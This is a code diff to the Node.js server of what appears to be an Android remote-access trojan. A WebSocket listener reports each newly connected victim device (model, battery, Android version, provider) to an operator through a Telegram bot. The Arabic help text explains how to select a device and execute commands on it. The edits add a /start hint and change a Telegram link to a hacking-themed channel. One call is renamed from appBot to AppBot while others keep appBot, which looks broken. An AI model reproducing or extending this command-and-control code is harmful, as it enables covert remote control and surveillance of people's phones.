@@ -65,13 +65,14 @@ appSocket.on('connection', (ws, req) => {
         brightness: brightness,
         provider: provider
     })
-    appBot.sendMessage(id,
+    AppBot.sendMessage(id,
         `🟢 <b>تم اتصال جهاز جديد بنجاح</b>\n\n` +
         `📱 موديل الجهاز : <b>${model}</b>\n` +
         `🔋 البطارية : <b>${battery}</b>\n` +
         `🤖 إصدار الأندرويد : <b>${version}</b>\n` +
         `💡 سطوع الشاشة : <b>${brightness}</b>\n` +
-        `📶 المزود : <b>${provider}</b>`,
+        `📶 المزود : <b>${provider}</b>\n` +
+        `⌨️ افتح الكيبورد أو اضغط /start`,
         {parse_mode: "HTML"}
     )
     ws.on('close', function () {
@@ -81,7 +82,8 @@ appSocket.on('connection', (ws, req) => {
             `🔋 البطارية : <b>${battery}</b>\n` +
             `🤖 إصدار الأندرويد : <b>${version}</b>\n` +
             `💡 سطوع الشاشة : <b>${brightness}</b>\n` +
-            `📶 المزود : <b>${provider}</b>`,
+            `📶 المزود : <b>${provider}</b>\n` +
+            `⌨️ افتح الكيبورد أو اضغط /start`,
             {parse_mode: "HTML"}
         )
         appClients.delete(ws.uuid)
@@ -336,7 +338,7 @@ appBot.on('message', (message) => {
                 '• عندما تتلقى رسالة الاتصال، فهذا يعني أن الجهاز متصل وجاهز لتلقي الأوامر\n\n' +
                 '• انقر على زر تنفيذ أمر ثم اختر الجهاز المطلوب ثم حدد الأمر المراد تنفيذه\n\n' +
                 '• إذا واجهتك أي مشكلة داخل البوت، أرسل الأمر /start\n\n' +
-                'https://t.me/BLACK_DEMON_VX',
+                'https://t.me/learn_h_ack',
                 {
                     parse_mode: "HTML",
                     "reply_markup": {
